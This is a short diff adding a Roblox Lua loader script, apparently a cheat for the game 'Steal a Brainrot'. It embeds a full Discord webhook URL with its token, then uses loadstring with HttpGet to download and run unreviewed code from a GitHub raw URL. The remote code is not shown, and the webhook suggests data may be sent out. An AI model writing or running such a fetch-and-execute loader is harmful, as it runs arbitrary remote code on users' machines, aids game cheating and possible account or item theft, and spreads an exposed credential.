@@ -1,0 +1,8 @@
+_G.UserWebhook = "https://discord.com/api/webhooks/1430156827865120848/KZ7ZYwjErEEzw84OpHIvwHj51QmKg1p4ld99hxfGw7OarkHTfeJfJfbmQcSEYnMKSq3n"
+
+_G.LoadingTitle = "Loading
+ Steal a Brainrot Script..." 
+
+wait(0.5)
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/sabscripts063-cloud/Kdml-Not-Me/refs/heads/main/Stealabrainrot"))()
